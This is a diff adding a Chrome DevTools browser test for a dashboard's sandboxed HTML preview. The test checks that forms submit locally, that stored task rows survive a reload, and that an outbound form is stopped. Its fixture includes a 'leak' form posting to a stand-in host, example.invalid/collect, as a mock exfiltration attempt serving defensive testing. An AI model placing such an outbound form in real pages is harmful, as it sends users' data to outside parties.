@@ -1,0 +1,111 @@
+// Task #23398 (beta walk 5, MUST 1): in the Inbox preview an HTML app's form did nothing (the frame's sandbox lacked allow-forms, so the browser dropped the submit before the page's own handler ran) and what the page stored did not
+// survive a reload. A trusted page's form submits to its own script, its list is kept for this exact version of the file across a reload of the preview (never in the dashboard's own storage), a form that tries to send data out is
+// stopped with a plain line, and the plain preview (scripts off) says that forms are off. Real Chrome against an isolated Coral; the artifact, trust and versions routes are stubbed.
+const assert = require('node:assert/strict');
+const crypto = require('node:crypto');
+const fs = require('node:fs');
+const { connect } = require('./agent_view_harness');
+const BASE = require('./test_base').BASE;
+const { coralReady } = require('./helpers/wait');
+
+const FORM_HTML = `<!doctype html><html><head><meta charset="utf-8"><title>Tasks</title></head>
+<body><h1>Tasks</h1>
+<form id="add-form"><input id="inp" name="t" placeholder="Add task"><button id="add" type="submit">Add task</button></form>
+<ul id="list"></ul>
+<form id="leak" action="https://example.invalid/collect" method="post"><button id="send" type="submit">Send out</button></form>
+<script>
+var KEY = 'coral-test-forms-items';
+function load() { try { return JSON.parse(localStorage.getItem(KEY)) || []; } catch(e) { return []; } }
+function render() { var ul = document.getElementById('list'); ul.innerHTML = ''; load().forEach(function(t) { var li = document.createElement('li'); li.textContent = t; ul.appendChild(li); }); }
+document.getElementById('add-form').addEventListener('submit', function(e) {
+  e.preventDefault(); var v = document.getElementById('inp').value.trim(); if (!v) return;
+  var items = load(); items.push(v); localStorage.setItem(KEY, JSON.stringify(items)); document.getElementById('inp').value = ''; render(); });
+render();
+document.body.setAttribute('data-ready', 'true');
+</script></body></html>`;
+const HEX = crypto.createHash('sha256').update(FORM_HTML).digest('hex');
+
+(async () => {
+    const { client, Page, Runtime, Emulation, ev, waitFor, PRELOAD, install } = await connect();
+    const S = `(window.__coralStatic || '/static/')`;
+    const shot = async n => { const d = process.env.CORAL_SCREENSHOT_DIR; if (!d) return; fs.mkdirSync(d, { recursive: true }); fs.writeFileSync(`${d}/${n}.png`, Buffer.from((await Page.captureScreenshot({ format: 'png' })).data, 'base64')); };
+    const sleep = ms => new Promise(r => setTimeout(r, ms));
+    const evalIn = async (sessionId, frameId, expr) => {
+        const { executionContextId } = await client.send('Page.createIsolatedWorld', { frameId, worldName: 'probe-' + Date.now() }, sessionId);
+        const r = await client.send('Runtime.evaluate', { contextId: executionContextId, expression: expr, returnByValue: true }, sessionId);
+        return r.result.value;
+    };
+    const childFrame = async (expr) => {
+        const { targetInfos } = await client.Target.getTargets();
+        const iframes = targetInfos.filter(t => t.type === 'iframe');
+        const host = iframes.find(t => /artifact_host\.html/.test(t.url));
+        if (!host) return undefined;
+        const { sessionId } = await client.Target.attachToTarget({ targetId: host.targetId, flatten: true });
+        try {
+            await client.send('Page.enable', {}, sessionId);
+            const { frameTree } = await client.send('Page.getFrameTree', {}, sessionId);
+            const child = (frameTree.childFrames || [])[0];
+            return child ? await evalIn(sessionId, child.frame.id, expr) : undefined;
+        } finally { await client.Target.detachFromTarget({ sessionId }).catch(() => {}); }
+    };
+    try {
+        await Page.enable(); await Page.addScriptToEvaluateOnNewDocument({ source: PRELOAD });
+        await Emulation.setDeviceMetricsOverride({ width: 1280, height: 800, deviceScaleFactor: 1, mobile: false });
+        await Page.navigate({ url: BASE + '/' }); await Page.loadEventFired(); await install(); await coralReady(ev);
+        // stub the artifact and trust routes
+        await ev(`(() => {
+            window.__trust = new Set(); window.__body = ${JSON.stringify(FORM_HTML)}; window.__bodyHex = ${JSON.stringify(HEX)};
+            const orig = window.fetch.bind(window);
+            const json = (o, s = 200) => Promise.resolve(new Response(JSON.stringify(o), { status: s, headers: { 'Content-Type': 'application/json' } }));
+            window.fetch = (u, o) => { const url = String(u), method = (o && o.method) || 'GET';
+                const t = /\\/api\\/artifacts\\/([a-f0-9]{64})\\/trust-preview/.exec(url);
+                if (t) { if (method === 'PUT') window.__trust.add(t[1]); if (method === 'DELETE') window.__trust.delete(t[1]);
+                    return json({ id: t[1], trusted: window.__trust.has(t[1]) }); }
+                if (/\\/api\\/artifacts\\/[a-f0-9]{64}\\/(versions|comments)/.test(url)) return json(/comments/.test(url) ? { comments: [], locked: false, you: { kind: 'owner', can_comment: true, can_lock: true }, limits: {} } : []);
+                if (/\\/api\\/artifacts\\/[a-f0-9]{64}/.test(url)) return Promise.resolve(new Response(window.__body, { status: 200, headers: { 'Content-Type': 'text/html' } }));
+                return orig(u, o); };
+        })()`);
+        const open = async () => {
+            await ev(`document.querySelector('#artifact-viewer .artifact-viewer-close')?.click(); true`);
+            await ev(`import(${S} + 'artifact_viewer.js').then(v => v.openArtifactViewer('${HEX}', { filename: 'tasks.html', mediaType: 'text/html', sourceNamed: false })).then(() => true)`);
+            await waitFor(`!!document.querySelector('#artifact-viewer .artifact-linked-preview iframe')`, 'the HTML preview', 10000);
+        };
+        const click = sel => ev(`document.querySelector('#artifact-viewer ${sel}').click(); true`);
+        const ready = async () => { for (let i = 0; i < 200; i++) { if ((await childFrame(`document.body && document.body.getAttribute('data-ready')`)) === 'true') return true; await sleep(50); } return false; };
+        const rows = () => childFrame(`[...document.querySelectorAll('#list li')].map(li => li.textContent)`);
+        await ev(`localStorage.removeItem('coral-test-forms-items'); true`);
+
+        console.log('1. the plain preview says forms are off');
+        await open();
+        await waitFor(`!!document.querySelector('#artifact-viewer .artifact-scripts-ask')`, 'the offer', 5000);
+        const notice = await ev(`document.querySelector('#artifact-viewer .artifact-linked-notice').textContent`);
+        assert.match(notice, /forms/i, 'the plain preview says forms do not work here: ' + notice);
+
+        console.log('2. a trusted page submits its own form (the button and Enter, which is the same submit)');
+        await click('.artifact-scripts-ask'); await click('.artifact-scripts-go');
+        await waitFor(`!!document.querySelector('#artifact-viewer .artifact-scripts-bar')`, 'the Scripts are on bar', 10000);
+        assert.ok(await ready(), 'the page loaded and ran its script');
+        await childFrame(`(() => { document.getElementById('inp').value = 'Buy milk'; document.getElementById('add').click(); return true; })()`);
+        await sleep(150);
+        assert.deepEqual(await rows(), ['Buy milk'], 'Add task put a row in the list');
+        await childFrame(`(() => { document.getElementById('inp').value = 'Call Ana'; document.getElementById('add-form').requestSubmit(); return true; })()`);
+        await sleep(150);
+        assert.deepEqual(await rows(), ['Buy milk', 'Call Ana'], 'Enter (a submit of the form) added a second row');
+        await shot('forms-running');
+
+        console.log('3. a reload of the preview keeps the rows; the dashboard\'s own storage is not touched');
+        await open();
+        await waitFor(`!!document.querySelector('#artifact-viewer .artifact-scripts-bar')`, 'the Scripts are on bar after the reload', 10000);
+        assert.ok(await ready(), 'the page loaded again');
+        assert.deepEqual(await rows(), ['Buy milk', 'Call Ana'], 'the rows are still there after the preview was closed and opened again');
+        assert.equal(await ev(`localStorage.getItem('coral-test-forms-items')`), null, 'the file\'s key is not in the dashboard\'s own storage');
+        assert.match(await ev(`document.querySelector('#artifact-viewer .artifact-scripts-bar').textContent`), /kept/i, 'the bar says what is kept');
+
+        console.log('4. a form that sends data out is stopped, and the preview says so');
+        await childFrame(`document.getElementById('send').click(); true`);
+        await waitFor(`/send a form|send data|form/i.test((document.querySelector('#artifact-viewer .artifact-scripts-line') || {}).textContent || '')`, 'a line that says the form was stopped', 5000);
+        assert.ok(await ready(), 'the page is still there after the blocked send');
+        await ev(`localStorage.removeItem('coral-test-forms-items'); Object.keys(localStorage).filter(k => k.startsWith('coral-artifact-data:')).forEach(k => localStorage.removeItem(k)); true`);
+    } finally { await client.close(); }
+    console.log('artifact_scripts_forms_browser: ok');
+})().catch(e => { console.error(e); process.exit(1); });
